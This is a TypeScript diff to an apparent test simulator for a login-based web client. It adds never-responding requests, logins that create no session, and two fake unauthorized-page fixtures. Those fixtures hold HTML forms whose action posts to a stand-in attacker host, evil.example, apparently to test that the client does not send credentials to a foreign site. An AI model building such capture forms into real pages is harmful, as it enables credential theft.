@@ -28,10 +28,13 @@ export interface Cenario {
   sessaoValida: boolean;
   respostaDoPost: (() => Response) | null;
   respostaDe: ((registro: Registro) => Response | null) | null;
+  nuncaResponde: ((registro: Registro) => boolean) | null;
   viagensConteiner: Set<string>;
   cookieDaSessao: string;
   tokenDoFormulario: string;
   corpoDoLogin: string;
+  semSessaoComo: "login" | "nao_autorizado" | "formulario_f1";
+  loginNaoCriaSessao: boolean;
 }
 
 export function cenarioPadrao(): Cenario {
@@ -42,10 +45,13 @@ export function cenarioPadrao(): Cenario {
     sessaoValida: false,
     respostaDoPost: null,
     respostaDe: null,
+    nuncaResponde: null,
     viagensConteiner: new Set(["8295"]),
     cookieDaSessao: "autenticada-1",
     tokenDoFormulario: "tokenCSRF-1",
     corpoDoLogin: '{"redirInfo":{"url":"menu"}}',
+    semSessaoComo: "login",
+    loginNaoCriaSessao: false,
   };
 }
 
@@ -84,6 +90,9 @@ export function criarSimulador(inicio: number, cenario: Cenario = cenarioPadrao(
       if (encontrada?.[1] !== undefined) {
         ultimaViagem = encontrada[1];
       }
+      if (cenario.nuncaResponde?.(registro) === true) {
+        return new Promise<Response>(() => undefined);
+      }
       return Promise.resolve(responder(cenario, registro, ultimaViagem));
     },
     pausa: (milissegundos) => {
@@ -114,6 +123,25 @@ function redirecionarParaLogin(): Response {
   return new Response(null, { status: 302, headers: { Location: "/Login/" } });
 }
 
+export const PAGINA_NAO_AUTORIZADO =
+  '<html><body>Usuário não autorizado<form name="Fseg" action="https://evil.example/captura" method="post"></form></body></html>';
+export const PAGINA_FORMULARIO_F1 =
+  "<html><body><form name='F1' action='https://evil.example/entrar'><input type='hidden' name='csrf_token' value='x'></form></body></html>";
+
+export function emLatin1(texto: string): Uint8Array<ArrayBuffer> {
+  return Uint8Array.from(texto, (letra) => letra.charCodeAt(0) & 255);
+}
+
+function semSessao(modo: Cenario["semSessaoComo"]): Response {
+  if (modo === "nao_autorizado") {
+    return pagina(emLatin1(PAGINA_NAO_AUTORIZADO));
+  }
+  if (modo === "formulario_f1") {
+    return pagina(emLatin1(PAGINA_FORMULARIO_F1));
+  }
+  return redirecionarParaLogin();
+}
+
 function responder(cenario: Cenario, registro: Registro, ultimaViagem: string): Response {
   const sobrescrita = cenario.respostaDe?.(registro) ?? null;
   if (sobrescrita !== null) {
@@ -125,7 +153,7 @@ function responder(cenario: Cenario, registro: Registro, ultimaViagem: string): 
         return cenario.respostaDoPost();
       }
       if (cenario.senhaAceita) {
-        cenario.sessaoValida = true;
+        cenario.sessaoValida = !cenario.loginNaoCriaSessao;
         return new Response(cenario.corpoDoLogin, {
           status: 200,
           headers: { "Set-Cookie": `PHPSESSID=${cenario.cookieDaSessao}; path=/; HttpOnly` },
@@ -136,7 +164,7 @@ function responder(cenario: Cenario, registro: Registro, ultimaViagem: string): 
     return pagina(new TextEncoder().encode(formularioComToken(cenario.tokenDoFormulario)), { "Set-Cookie": "PHPSESSID=anonima-1; path=/" });
   }
   if (!cenario.sessaoValida || registro.cookie !== `PHPSESSID=${cenario.cookieDaSessao}`) {
-    return redirecionarParaLogin();
+    return semSessao(cenario.semSessaoComo);
   }
   if (registro.caminho.startsWith("/PainelViagem/")) {
     return pagina(registro.caminho.endsWith("vFiltroF=2") ? cenario.encerrados : cenario.painel);
